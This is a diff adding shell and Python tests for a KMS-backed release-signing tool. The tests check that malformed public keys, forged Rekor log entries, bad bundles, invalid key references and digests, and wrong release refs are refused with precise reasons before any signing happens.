+files = {"garbage": "not a key\n", "before": "note\n" + pem, "after": pem + "note\n", "two": pem + pem,
+         "two_other": pem + other, "other": other, "empty": "", "nonl": pem.rstrip("\n"), "extranl": pem + "\n",
+         "leadnl": "\n" + pem, "spaceeol": pem.replace("\n", " \n", 2), "crlf": pem.replace("\n", "\r\n"),
+         "private": open(w + "/rel.key").read(),
+         "wrap32": "-----BEGIN PUBLIC KEY-----\n" + wrap + "\n-----END PUBLIC KEY-----\n"}
+for n, t in files.items():
+    open(w + "/h2k/key-" + n + ".pub", "w", newline="").write(t)
+PY
+KDIR="$work/h2k"
+nomatch="does not match the kms key"; noread="cannot read the rekor url of the signing config|or the public key"
+for kind in dsse dig; do
+  for n in garbage other empty private; do
+    KPK="$KDIR/key-$n.pub" KSIGN=no kexp "H2 F4 kms-sign $kind: --public-key key-$n is refused before KMS signs" \
+      "$nomatch|key-$n.pub" $kind
+  done
+  KPK="$KDIR/key-missing.pub" KSIGN=no kexp "H2 F4 kms-sign $kind: a missing --public-key file is refused" \
+    "$nomatch|key-missing.pub" $kind
+  for n in before after two two_other nonl extranl leadnl spaceeol; do
+    KPK="$KDIR/key-$n.pub" KSIGN=no kexp \
+      "H2 F4 kms-sign $kind: --public-key key-$n is the KMS key but not one bare PEM block: refused" "$noread" $kind
+  done
+  for n in crlf wrap32; do
+    rc=0; KPK="$KDIR/key-$n.pub" kms_try $kind || rc=$?
+    [ "$rc" = 0 ] && [ -s "$KB" ] \
+      && ok "H2 F4 kms-sign $kind: --public-key key-$n (the KMS key, CRLF or 32-column lines) is accepted" \
+      || bad "H2 F4 kms-sign $kind: --public-key key-$n (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+  done
+done
+# the same refusals reached through sign and sign-record: one line `refused at sign: REASON` (or at sign-record)
+sreason() { grep -m1 -E '^refused at (sign|sign-record|kms-sign): ' "$work/err" \
+  | sed -E 's/^refused at [a-z-]+: //' || true; }
+SIGNA=(sign --check --items "$work/items.json" --build-record "$work/build_coll.json" --policy "$work/policy.json"
+  --digests "$work/digests.json" --aws "$work/fakebin/aws")
+for n in before garbage; do
+  rc=0; KN=$((KN + 1)); krun "${SIGNA[@]}" --public-key "$KDIR/key-$n.pub" --out "$work/sd/h2s$KN" || rc=$?
+  [ "$n" = garbage ] && want="$nomatch" || want="$noread"
+  l1=$(grep -m1 '^refused at sign: ' "$work/err" || true); IFS='|' read -r -a ws <<< "$want"; miss=0
+  for x in "${ws[@]}"; do sreason | tr 'A-Z' 'a-z' | grep -F -q -- "$x" || miss=1; done
+  [ "$rc" = 1 ] && [ "$miss" = 0 ] && [ -n "$(sreason)" ] \
+    && [ ! -s "$work/kmssign-argv.log" ] && [ ! -e "$work/sd/h2s$KN" ] \
+    && ok "H2 F4 sign: --public-key key-$n is refused: its reason, KMS never signs" \
+    || bad "H2 F4 sign: --public-key key-$n (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+done
+SRA=(sign-record --payload "$KSTMT" --template "$work/template.json" --aws "$work/fakebin/aws")
+rc=0; KN=$((KN + 1)); R="$KDIR/sr$KN/a.json"
+RELEASE_KMS_KEY_REF=$KREF krun "${SRA[@]}" --public-key "$KDIR/key-after.pub" --out "$R" || rc=$?
+l1=$(grep -m1 '^refused at sign: ' "$work/err" || true)
+[ "$rc" = 1 ] && sreason | grep -F -q "cannot read the Rekor URL of the signing config" \
+  && [ -n "$(sreason)" ] && [ ! -s "$work/kmssign-argv.log" ] && [ ! -e "$R" ] \
+  && ok "H2 F4 sign-record: a --public-key with text after the PEM is refused before KMS signs, no record is left" \
+  || bad "H2 F4 sign-record: --public-key key-after (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+rc=0; KN=$((KN + 1)); R="$KDIR/sr$KN/a.json"
+RELEASE_KMS_KEY_REF=$KREF krun "${SRA[@]}" --public-key "$work/rel.pub" --out "$R" || rc=$?
+[ "$rc" = 0 ] && [ -s "$R" ] && [ -s "${R%.json}.rekor.json" ] && [ "$(wc -l < "$work/kmssign-argv.log")" = 1 ] \
+  && ok "H2 F3 sign-record: an honest Rekor gives the record and its entries file, KMS asked once" \
+  || bad "H2 F3 sign-record control (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+# sign and sign-record over the log checks (F1/F2/F3): one refusal line with the reason
+for m in set_bad logid_other noproof path_wrong cp_size cp_root cp_sig_other envhash_wrong payhash_wrong sigs_two \
+         ver_other body_junk entries0 status200; do
+  rc=0; KN=$((KN + 1)); FAKE2_MODE=$m krun "${SIGNA[@]}" --public-key "$work/rel.pub" --out "$work/sd/h2s$KN" || rc=$?
+  l1=$(grep -m1 '^refused at sign: ' "$work/err" || true)
+  [ "$rc" = 1 ] && [ -n "$(sreason)" ] && [ -n "$(sreason)" ] \
+    && [ -s "$work/kmssign-argv.log" ] && [ ! -e "$work/sd/h2s$KN" ] \
+    && ok "H2 F1/F2 sign: a Rekor answer '$m' ends sign with its reason: $(sreason | cut -c1-80)" \
+    || bad "H2 F1/F2 sign: a Rekor answer '$m' (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+  rc=0; KN=$((KN + 1)); R="$KDIR/sr$KN/a.json"
+  FAKE2_MODE=$m RELEASE_KMS_KEY_REF=$KREF krun "${SRA[@]}" --public-key "$work/rel.pub" --out "$R" || rc=$?
+  [ "$rc" = 1 ] && [ -n "$(sreason)" ] && [ -n "$(sreason)" ] \
+    && [ ! -e "$R" ] && [ ! -e "${R%.json}.rekor.json" ] \
+    && ok "H2 F1/F2 sign-record: a Rekor answer '$m' leaves no record and no entries file: $(sreason | cut -c1-80)" \
+    || bad "H2 F1/F2 sign-record: a Rekor answer '$m' (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+done
+BP='(bundle-check: refused|refused at bundle-check): '
+bcreason() { grep -m1 -E "^$BP" "$work/err" | sed -E "s/^$BP//" || true; }
+BCA=(bundle-check --digest "$KDIG" --signing-config "$KCFG")
+# bcexp LABEL "word|word" BUNDLE [bundle-check options that follow the first three]
+bcexp() { local l=$1 w=$2 b=$3 x rr rc=0 miss=0; shift 3
+  krun "${BCA[@]}" --bundle "$b" --public-key "$work/rel.pub" "$@" || rc=$?
+  rr=$(bcreason | tr 'A-Z' 'a-z'); [ -n "$rr" ] || miss=1
+  IFS='|' read -r -a ws <<< "$w"; for x in "${ws[@]}"; do grep -F -q -- "$x" <<< "$rr" || miss=1; done
+  if [ "$rc" = 1 ] && [ "$miss" = 0 ] && ! crashed; then ok "$l"
+  else bad "$l (exit $rc, wanted 1 and '$w' in the refusal; $(head -c 300 "$work/err" | tr '\n' ' '))"; fi; }
+mkb() { python3 "$KDIR/mkbundle.py" "$work/shim2" "$work" "$1" "$KDIG" "$KDIR/bc-$1.json"; echo "$KDIR/bc-$1.json"; }
+good=$(mkb ok); rc=0; krun "${BCA[@]}" --bundle "$good" --public-key "$work/rel.pub" || rc=$?
+[ "$rc" = 0 ] && ok "H2 F2 bundle-check: the honest hashedrekord bundle is accepted (control)" \
+  || bad "H2 F2 bundle-check control (exit $rc; $(head -c 300 "$work/err"))"
+while IFS== read -r m w; do
+  bcexp "H2 F2 bundle-check: the entry '$m' is refused: $w" "$w" "$(mkb "$m")"
+done <<'TBL'
+hr_digest=tlogentries: the rekor entry names another digest than the signed control stream
+hr_alg=tlogentries: the rekor entry names another digest than the signed control stream
+hr_sig=tlogentries: the rekor entry names another signature than the one made
+hr_key=tlogentries: the rekor entry names another public key than build/keys/release.rsa.pub
+kind_other=tlogentries: the rekor entry is not a hashedrekord 0.0.1
+api_other=tlogentries: the rekor entry is not a hashedrekord 0.0.1
+body_junk=tlogentries: the rekor entry carries no readable hashedrekord body
+idx_bad=tlogentries: the rekor entry has no logindex
+itime_bad=tlogentries: the rekor entry has no integratedtime
+set_bad=tlogentries: the signed entry timestamp does not verify against the pinned rekor key
+set_otherkey=tlogentries: the signed entry timestamp does not verify against the pinned rekor key
+logid_other=tlogentries: the entry names another log than the pinned rekor key
+noproof=tlogentries: rekor entry has no usable inclusion proof (a signed entry timestamp alone is not enough)
+path_wrong=tlogentries: rekor entry is not in the tree: its audit path does not lead to the root hash
+cp_size=tlogentries: rekor entry checkpoint names another log or another tree size
+cp_origin=tlogentries: rekor entry checkpoint names another log or another tree size
+cp_root=tlogentries: rekor entry checkpoint names another root hash than the inclusion proof
+cp_sig_other=tlogentries: rekor entry checkpoint is not signed by the policy's rekor key
+cp_nosig=tlogentries: rekor entry checkpoint is not signed by the policy's rekor key
+TBL
+bcexp "H2 F2 bundle-check: a good bundle for another --digest is refused" \
+  "tlogentries: the rekor entry names another digest" "$good" --digest "$(printf 'cd%.0s' {1..32})"
+python3 - "$good" "$KDIR" <<'PY'
+import json, sys
+g, d = sys.argv[1], sys.argv[2]
+b = json.load(open(g)); e = b["verificationMaterial"]["tlogEntries"]
+def w(n, x): json.dump(x, open(d + "/bc-" + n + ".json", "w"))
+w("two", dict(b, verificationMaterial={"tlogEntries": e * 2}))
+w("zero", dict(b, verificationMaterial={"tlogEntries": []}))
+w("cert", dict(b, verificationMaterial={"tlogEntries": e, "certificate": {"rawBytes": "AA=="}}))
+w("chain", dict(b, verificationMaterial={"tlogEntries": e, "x509CertificateChain": {}}))
+w("nolog", dict(b, verificationMaterial={})); w("nosig", {"verificationMaterial": b["verificationMaterial"]})
+w("badsig", dict(b, messageSignature={"signature": "!!!"}))
+open(d + "/bc-notjson.json", "w").write("not json")
+PY
+ONE="the bundle does not hold exactly one tlogentries item"; CERT="the bundle kms-sign wrote carries a certificate"
+bcexp "H2 F2 bundle-check: two entries are refused" "$ONE" "$KDIR/bc-two.json"
+bcexp "H2 F2 bundle-check: no entry is refused" "$ONE" "$KDIR/bc-zero.json"
+bcexp "H2 F2 bundle-check: a certificate is refused" "$CERT" "$KDIR/bc-cert.json"
+bcexp "H2 F2 bundle-check: a certificate chain is refused" "$CERT" "$KDIR/bc-chain.json"
+for b in nolog nosig badsig notjson; do
+  bcexp "H2 F2 bundle-check: the bundle '$b' is not readable" "is not readable with its signature and tlogentries" \
+    "$KDIR/bc-$b.json"
+done
+bcexp "H2 F2 bundle-check: a missing bundle is not readable" "is not readable with its signature and tlogentries" \
+  "$KDIR/absent.json"
+# F4 on bundle-check: the key file is read by release_pub_pem alone (the entry's key is compared as DER after it)
+for n in garbage before after two two_other nonl extranl leadnl spaceeol empty private; do
+  bcexp "H2 F4 bundle-check: --public-key key-$n is refused: cannot read the public key" "cannot read the public key" \
+    "$good" --public-key "$KDIR/key-$n.pub"
+done
+bcexp "H2 F4 bundle-check: a missing --public-key file is refused: cannot read the public key" \
+  "cannot read the public key" "$good" --public-key "$KDIR/absent.pub"
+bcexp "H2 F4 bundle-check: another key than the entry's is refused" \
+  "tlogentries: the rekor entry names another public key" "$good" --public-key "$KDIR/key-other.pub"
+for n in crlf wrap32; do
+  rc=0; krun "${BCA[@]}" --bundle "$good" --public-key "$KDIR/key-$n.pub" || rc=$?
+  [ "$rc" = 0 ] && ok "H2 F4 bundle-check: --public-key key-$n (CRLF or 32-column lines) is accepted" \
+    || bad "H2 F4 bundle-check key-$n (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+done
+knew() { local l=$1 w=$2 x r rc=0 miss=0; kms_try "$3" || rc=$?
+  r=$(grep -m1 '^refused at kms-sign: ' "$work/err" | tr 'A-Z' 'a-z' || true); [ -n "$r" ] || miss=1
+  IFS='|' read -r -a ws <<< "$w"; for x in "${ws[@]}"; do grep -F -q -- "$x" <<< "$r" || miss=1; done
+  if [ "$rc" = 1 ] && [ "$miss" = 0 ] && ! crashed && ! grep -q '^kms-sign: refused' "$work/err"; then ok "$l"
+  else bad "$l (exit $rc, wanted 1 and a line 'refused at kms-sign: ' with '$w', no 'kms-sign: refused'; \
+$(head -c 300 "$work/err" | tr '\n' ' '))"; fi; }
+NOSTMT="is missing, empty or not one json object"
+KST="$KDIR/absent-statement.json" knew "H2 F5 kms-sign: a missing statement file is refused at kms-sign" \
+  "the statement file|$NOSTMT" dsse
+KST="$KDIR/key-garbage.pub" knew "H2 F5 kms-sign: a statement that is not one JSON object is refused at kms-sign" \
+  "$NOSTMT" dsse
+KPK="$KDIR/key-other.pub" knew "H2 F5 kms-sign --dsse-statement: a key file other than the KMS key is refused" \
+  "$nomatch" dsse
+KPK="$KDIR/key-other.pub" knew "H2 F5 kms-sign --digest: a key file other than the KMS key is refused" \
+  "$nomatch" dig
+FAKE2_MODE=set_bad knew "H2 F5 kms-sign --dsse-statement: a Rekor refusal is refused at kms-sign" \
+  "rekor's answer: the signed entry timestamp does not verify" dsse
+FAKE2_MODE=entries0 knew "H2 F5 kms-sign --digest: a Rekor refusal is refused at kms-sign" \
+  "rekor answered with 0 entries" dig
+FAKE_AWS_RC=255 knew "H2 F5 kms-sign: a failing aws CLI is refused at kms-sign" \
+  "aws kms get-public-key failed (exit 255, error accessdeniedexception)" dsse
+FAKE_ALGS='["RSASSA_PSS_SHA_256"]' knew "H2 F5 kms-sign: a key without the algorithm is refused at kms-sign" \
+  "does not support rsassa_pkcs1_v1_5_sha_256" dig
+KEXISTS="already exists; kms-sign writes only files it makes and removes none of another's"
+: > "$KDIR/exists.sig"; : > "$KDIR/exists.bundle"; rc=0
+krun kms-sign --key-ref "$KREF" --aws "$work/fakebin/aws" --signing-config "$KCFG" --public-key "$work/rel.pub" \
+  --digest "$KDIG" --out "$KDIR/exists.sig" --bundle "$KDIR/new.bundle" || rc=$?
+r=$(grep -m1 '^refused at kms-sign: ' "$work/err" || true)
+[ "$rc" = 1 ] && grep -F -q "exists.sig $KEXISTS" <<< "$r" \
+  && [ ! -s "$work/kmssign-argv.log" ] && [ ! -e "$KDIR/new.bundle" ] && [ ! -s "$KDIR/exists.sig" ] \
+  && ok "H2 F5 kms-sign --digest: an existing --out is refused at kms-sign before any aws call, and left as it was" \
+  || bad "H2 F5 kms-sign: an existing --out (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+for kind in dig dsse; do
+  rc=0
+  if [ $kind = dig ]; then a=(--digest "$KDIG" --out "$KDIR/fresh.sig"); else a=(--dsse-statement "$KSTMT"); fi
+  rm -f "$KDIR/fresh.sig"
+  krun kms-sign --key-ref "$KREF" --aws "$work/fakebin/aws" --signing-config "$KCFG" --public-key "$work/rel.pub" \
+    "${a[@]}" --bundle "$KDIR/exists.bundle" || rc=$?
+  r=$(grep -m1 '^refused at kms-sign: ' "$work/err" || true)
+  [ "$rc" = 1 ] && grep -F -q "exists.bundle $KEXISTS" <<< "$r" \
+    && [ ! -s "$work/kmssign-argv.log" ] && [ ! -e "$KDIR/fresh.sig" ] \
+    && ok "H2 F5 kms-sign $kind: an existing --bundle is refused at kms-sign before any aws call" \
+    || bad "H2 F5 kms-sign $kind: an existing --bundle (exit $rc; $(head -c 300 "$work/err" | tr '\n' ' '))"
+done
+# usage errors keep their wording and exit 2, and make no aws call
+kuse() { local l=$1 w=$2 rc=0; shift 2
+  krun kms-sign --aws "$work/fakebin/aws" --signing-config "$KCFG" --public-key "$work/rel.pub" "$@" || rc=$?
+  [ "$rc" = 2 ] && grep -F -q -- "$w" "$work/err" && [ ! -s "$work/aws-argv.log" ] && ok "$l" \
+    || bad "$l (exit $rc, wanted 2 and '$w'; $(head -c 300 "$work/err" | tr '\n' ' '))"; }
+U="error: kms-sign: "; ALT="(or --dsse-statement FILE with --bundle)"
+kuse "H2 F5 kms-sign: --dsse-statement with --digest is a usage error" "${U}--dsse-statement takes no --digest" \
+  --key-ref "$KREF" --dsse-statement "$KSTMT" --digest "$KDIG" --bundle "$KDIR/u1.json"
+kuse "H2 F5 kms-sign: --dsse-statement with --out is a usage error" "${U}--dsse-statement takes no --out" \
+  --key-ref "$KREF" --dsse-statement "$KSTMT" --out "$KDIR/u2.sig" --bundle "$KDIR/u2.json"
+kuse "H2 F5 kms-sign: --dsse-statement with no --bundle is a usage error" "${U}--dsse-statement needs --bundle" \
+  --key-ref "$KREF" --dsse-statement "$KSTMT"
+kuse "H2 F5 kms-sign: --dsse-statement with a bad --key-ref is a usage error" "${U}needs --key-ref awskms:///<key>" \
+  --key-ref alias/x --dsse-statement "$KSTMT" --bundle "$KDIR/u3.json"
+kuse "H2 F5 kms-sign: a digest call with no --bundle is a usage error" "${U}needs --bundle $ALT" \
+  --key-ref "$KREF" --digest "$KDIG" --out "$KDIR/u4.sig"
+kuse "H2 F5 kms-sign: a digest call with no --out is a usage error" "${U}needs --out $ALT" \
+  --key-ref "$KREF" --digest "$KDIG" --bundle "$KDIR/u5.json"
+kuse "H2 F5 kms-sign: a call with neither a digest nor a statement is a usage error" "${U}needs --digest $ALT" \
+  --key-ref "$KREF" --out "$KDIR/u6.sig" --bundle "$KDIR/u6.json"
+kuse "H2 F5 kms-sign: a digest that is not 64 lowercase hex is a usage error" "--digest 64 lowercase hex" \
+  --key-ref "$KREF" --digest ABC --out "$KDIR/u7.sig" --bundle "$KDIR/u7.json"
+kuse "H2 F5 kms-sign: a bad --key-ref on a digest call is a usage error" \
+  "error: kms-sign: needs --key-ref awskms:///<key> and --digest 64 lowercase hex" \
+  --key-ref alias/x --digest "$KDIG" --out "$KDIR/u8.sig" --bundle "$KDIR/u8.json"
+# CD: the key reference is awskms:/// and a key id of letters, digits and : / _ . - only; the digest is 64 lowercase hex
+kacc() { local l=$1 rc=0; shift
+  krun kms-sign --aws "$work/fakebin/aws" --signing-config "$KCFG" --public-key "$work/rel.pub" "$@" || rc=$?
+  [ "$rc" != 2 ] && ! grep -F -q "needs --key-ref" "$work/err" && ok "$l" \
+    || bad "$l (exit $rc, wanted a call that passes the usage check; $(head -c 300 "$work/err" | tr '\n' ' '))"; }
+NL=$'\n'; KE=$(python3 -c 'print("\u00e9")'); K3=$(python3 -c 'print("\u0663")'); KW=$(python3 -c 'print("\uff41")')
+for r in awskms:///alias/fosterstack-release-signing awskms:///abc awskms:///a:b/c_d.e-f awskms:///0; do
+  kacc "CD kms-sign: --key-ref $r passes the usage check (digest call)" --key-ref "$r" --digest "$KDIG" \
+    --out "$KDIR/cd-$RANDOM.sig" --bundle "$KDIR/cd-$RANDOM.json"
+  kacc "CD kms-sign: --key-ref $r passes the usage check (statement call)" --key-ref "$r" --dsse-statement "$KSTMT" \
+    --bundle "$KDIR/cd-$RANDOM.json"
+done
+for r in awskms:// awskms:/// "awskms:///a b" "awskms:///$KE" "awskms:///$K3" "awskms:///${KW}bc" "awskms:///abc$NL" \
+         kms:///x awskms:/abc AWSKMS:///abc " awskms:///abc" awskms:///abc! "awskms:///a;b" "" alias/x; do
+  kuse "CD kms-sign: --key-ref '$r' is a usage error (digest call)" "error: kms-sign: needs --key-ref awskms:///<key>" \
+    --key-ref "$r" --digest "$KDIG" --out "$KDIR/cd-$RANDOM.sig" --bundle "$KDIR/cd-$RANDOM.json"
+  kuse "CD kms-sign: --key-ref '$r' is a usage error (statement call)" \
+    "error: kms-sign: needs --key-ref awskms:///<key>" \
+    --key-ref "$r" --dsse-statement "$KSTMT" --bundle "$KDIR/cd-$RANDOM.json"
+done
+for d in "${KDIG:1}" "${KDIG}a" "${KDIG^^}" "${KDIG:0:63}$K3" "${KDIG:0:63}$KW" "${KDIG:0:63}g" "${KDIG}$NL" \
+         "sha256:$KDIG" \
+         "${KDIG:0:62} a" ""; do
+  kuse "CD kms-sign: --digest '${d:0:70}' is a usage error: it is not 64 lowercase hex" "--digest 64 lowercase hex" \
+    --key-ref "$KREF" --digest "$d" --out "$KDIR/cd-$RANDOM.sig" --bundle "$KDIR/cd-$RANDOM.json"
+done
+kacc "CD kms-sign: a --digest of 0 to 9 and a to f passes the usage check" --key-ref "$KREF" \
+  --digest 0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef --out "$KDIR/cd-$RANDOM.sig" \
+  --bundle "$KDIR/cd-$RANDOM.json"
+h2pol() { python3 - "$work" "$@" <<'PY'
+import hashlib, json, subprocess, sys
+w, f, tag, ref = sys.argv[1:5]
+der = subprocess.run(["openssl", "pkey", "-pubin", "-in", w + "/rel.pub", "-outform", "DER"],
+                     capture_output=True, check=True).stdout
+tpl = json.load(open(w + "/template.json"))
+want = {"tag": tag, "ref": ref, "repository": tpl["repository"], "stages": tpl["stages"],
+        "rekor_public_key": open(w + "/rekor.pub").read(),
+        "release_key": {"key_id": hashlib.sha256(der).hexdigest(), "public_key": open(w + "/rel.pub").read()}}
+sys.exit(0 if open(f).read() == json.dumps(want, sort_keys=True, indent=1) + "\n" else 1)
+PY
+}
+h2make() { local l=$1 tag=$2 ref=$3; shift 3; local out="$work/h2-pol-$((++KN)).json" rc=0
+  run policy make --template "$work/template.json" "$@" --out "$out" || rc=$?
+  [ "$rc" = 0 ] && h2pol "$out" "$tag" "$ref" && ok "$l" \
+    || bad "$l (exit $rc: $(head -c 200 "$work/err" | tr '\n' ' '))"; }
+h2make "H2 F6 policy make --tag T writes exactly the policy of T at refs/tags/T (bytes pinned)" \
+  v0.3.0 refs/tags/v0.3.0 --tag v0.3.0
+h2make "H2 F6 policy make --tag T --ref refs/tags/T writes the same file" \
+  v0.3.0 refs/tags/v0.3.0 --tag v0.3.0 --ref refs/tags/v0.3.0
+h2make "H2 F6 policy make --tag T --ref refs/heads/main (the hotfix start) writes the tag T and the ref main" \
+  v0.3.1 refs/heads/main --tag v0.3.1 --ref refs/heads/main
+h2make "H2 F6 policy make --ref refs/tags/T alone writes the tag T taken from the ref" \
+  v0.3.2 refs/tags/v0.3.2 --ref refs/tags/v0.3.2
+h2make "H2 F6 policy make --tag takes the tag as given: a release candidate tag is the tag and the ref" \
+  v0.3.0-rc1 refs/tags/v0.3.0-rc1 --tag v0.3.0-rc1
+# h2no LABEL "words" ARGS...: policy make is refused with exactly this reason and writes no file
+h2no() { local l=$1 w=$2 out="$work/h2-pol-no-$((++KN)).json"; shift 2
+  expect_refuse "$l" "policy|$w" policy make --template "$work/template.json" "$@" --out "$out"
+  [ ! -e "$out" ] && ok "$l: no policy file" || bad "$l: a policy file was written"; }
+SNAP="snapshot version"; NEI="is neither refs/tags/v0.3.0 nor refs/heads/main"
+h2no "H2 F6 policy make --tag v0.0.0: the snapshot version has no policy" "$SNAP" --tag v0.0.0
+h2no "H2 F6 policy make --ref refs/tags/v0.0.0: the snapshot version has no policy" "$SNAP" --ref refs/tags/v0.0.0
+h2no "H2 F6 policy make --tag v0.0.0 --ref refs/tags/v0.0.0: the snapshot version has no policy" "$SNAP" \
+  --tag v0.0.0 --ref refs/tags/v0.0.0
+h2no "H2 F6 policy make --tag v0.0.0 --ref refs/heads/other: the snapshot is refused before the ref is judged" "$SNAP" \
+  --tag v0.0.0 --ref refs/heads/other
+h2no "H2 F6 policy make --ref refs/tags/v0.0.0-x: a snapshot prerelease has no policy" "$SNAP" --ref refs/tags/v0.0.0-x
+h2no "H2 F6 policy make --tag T --ref refs/heads/x: the ref is neither the tag's ref nor main" \
+  "ref 'refs/heads/x' $NEI" --tag v0.3.0 --ref refs/heads/x
+h2no "H2 F6 policy make --tag T --ref refs/tags/U: the ref is neither the tag's ref nor main" \
+  "ref 'refs/tags/v0.3.1' $NEI" --tag v0.3.0 --ref refs/tags/v0.3.1
+h2no "H2 F6 policy make --ref refs/heads/main alone: not a tag ref" "ref 'refs/heads/main' is not a tag ref" \
+  --ref refs/heads/main
+h2no "H2 F6 policy make --ref refs/tags/ alone: an empty tag is not a tag ref" "ref 'refs/tags/' is not a tag ref" \
+  --ref refs/tags/
+h2no "H2 F6 policy make with neither --tag nor --ref: not a tag ref" "ref none is not a tag ref"
+h2rk() { local n=$1 d="$work/h2rk-$1"; mkdir -p "$d"
+  cp "$work/template.json" "$work/sigstore-trust.json" "$work"/release-key-* "$d/"
+  python3 - "$work/rekor.pub" "$work/otherroot.pub" "$d/rekor.pub" "$n" <<'PY'
+import sys
+p, o, dest, v = open(sys.argv[1]).read(), open(sys.argv[2]).read(), sys.argv[3], sys.argv[4]
+t = {"before": "note\n" + p, "after": p + "note\n", "two": p + p, "leadnl": "\n" + p, "nonl": p.rstrip("\n"),
+     "crlf": p.replace("\n", "\r\n"), "garbage": "not a key\n", "empty": "", "other": o, "two_other": o + p}[v]
+open(dest, "w", newline="").write(t)
+PY
+  run policy make --template "$d/template.json" --tag v0.3.0 --out "$d/policy.json"; }
+for n in before after two leadnl nonl crlf; do
+  rc=0; h2rk $n || rc=$?
+  python3 - "$work/h2rk-$n" <<'PY' && same=yes || same=no
+import json, sys
+d = sys.argv[1]
+sys.exit(0 if json.load(open(d + "/policy.json"))["rekor_public_key"] == open(d + "/rekor.pub").read() else 1)
+PY
+  [ "$rc" = 0 ] && [ "$same" = yes ] \
+    && ok "H2 F4 policy make: a rekor.pub '$n' that holds the pinned key is accepted, the policy keeps the text read" \
+    || bad "H2 F4 policy make: rekor.pub '$n' (exit $rc, same text $same; $(head -c 200 "$work/err" | tr '\n' ' '))"
+done
+for n in garbage empty; do
+  rc=0; h2rk $n || rc=$?
+  l1=$(head -n 1 "$work/err")
+  [ "$rc" = 1 ] && [ "$l1" = "refused at policy: trust: the rekor key file is not a public key" ] \
+    && [ ! -e "$work/h2rk-$n/policy.json" ] \
+    && ok "H2 F4 policy make: a rekor.pub '$n' is refused: not a public key, no policy file" \
+    || bad "H2 F4 policy make: rekor.pub '$n' (exit $rc; $l1)"
+done
+SHA="refused at policy: trust: rekor_sha256 of the rekor key file does not match the committed trust file"
+for n in other two_other; do
+  rc=0; h2rk $n || rc=$?
+  l1=$(head -n 1 "$work/err")
+  [ "$rc" = 1 ] && [ "$l1" = "$SHA" ] \
+    && [ ! -e "$work/h2rk-$n/policy.json" ] \
+    && ok "H2 F4 policy make: a rekor.pub '$n' with the first key not the pinned one is refused, no policy file" \
+    || bad "H2 F4 policy make: rekor.pub '$n' (exit $rc; $l1)"
+done
+rc=0; h2rk before || true; rm "$work/h2rk-before/rekor.pub"
+run policy make --template "$work/h2rk-before/template.json" --tag v0.3.0 --out "$work/h2rk-before/p2.json" || rc=$?
+l1=$(head -n 1 "$work/err")
+[ "$rc" = 1 ] && grep -q '^refused at policy: trust: cannot read ' <<< "$l1" \
+  && ok "H2 F4 policy make: a missing rekor.pub is refused: cannot read" \
+  || bad "H2 F4 policy make: a missing rekor.pub (exit $rc; $l1)"
+h2tp() { local l=$1 w=$2 rc=0 left r; KN=$((KN + 1)); local bc=${3:-build_coll}
+  krun sign --check --items "$work/items.json" --build-record "$work/$bc.json" --template "$work/template.json" \
+    --digests "$work/digests.json" --out "$work/sd/h2tp$KN" --aws "$work/fakebin/aws" --public-key "$work/rel.pub" \
+    || rc=$?
+  left=$(ls -A "$work/h2tmp" | wc -l); r=$(head -n 1 "$work/err" | tr 'A-Z' 'a-z'); asked=no
+  [ -s "$work/kmssign-argv.log" ] && asked=yes
+  if [ -z "$w" ]; then
+    [ "$rc" = 0 ] && [ "$left" = 0 ] && [ -s "$work/sd/h2tp$KN/provenance.json" ] && ok "$l" \
+      || bad "$l (exit $rc, $left files left in TMPDIR; $r)"
+  else
+    [ "$rc" = 1 ] && [ "$left" = 0 ] && [ "$r" = "refused at sign: $w" ] && [ ! -s "$work/kmssign-argv.log" ] \
+      && [ ! -e "$work/sd/h2tp$KN" ] && ok "$l" \
+      || bad "$l (exit $rc, $left files left in TMPDIR, KMS asked $asked; $r)"
+  fi; }
+NOTPUSHED="is neither the pushed tag v0.3.0 nor a dispatch on main"; NOTAG="is not a release tag vx.y.z"
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: a pushed tag makes the policy and leaves no temporary file" ""
+GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: a dispatch on main makes the policy, no file is left" "" build_coll_main
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG=v0.3 \
+  h2tp "H2 F6 sign --check --template: RELEASE_TAG v0.3 is refused" "release_tag 'v0.3' $NOTAG"
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG= \
+  h2tp "H2 F6 sign --check --template: an empty RELEASE_TAG is refused" "release_tag '' $NOTAG"
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG=v0.3.0-rc1 \
+  h2tp "H2 F6 sign --check --template: RELEASE_TAG with a prerelease is refused" "release_tag 'v0.3.0-rc1' $NOTAG"
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=push RELEASE_TAG=v01.3.0 \
+  h2tp "H2 F6 sign --check --template: RELEASE_TAG with a leading zero is refused" "release_tag 'v01.3.0' $NOTAG"
+GITHUB_REF=refs/tags/v0.3.1 GITHUB_EVENT_NAME=push RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: a push of another tag is refused" \
+  "github_ref 'refs/tags/v0.3.1' (event 'push') $NOTPUSHED"
+GITHUB_REF=refs/heads/main GITHUB_EVENT_NAME=push RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: a push on main is refused" \
+  "github_ref 'refs/heads/main' (event 'push') $NOTPUSHED"
+GITHUB_REF=refs/tags/v0.3.0 GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG=v0.3.0 \
+  h2tp "H2 F6 sign --check --template: a dispatch on the tag is refused" \
+  "github_ref 'refs/tags/v0.3.0' (event 'workflow_dispatch') $NOTPUSHED"
+GITHUB_REF=refs/heads/x GITHUB_EVENT_NAME=workflow_dispatch RELEASE_TAG=v0.3.0 \
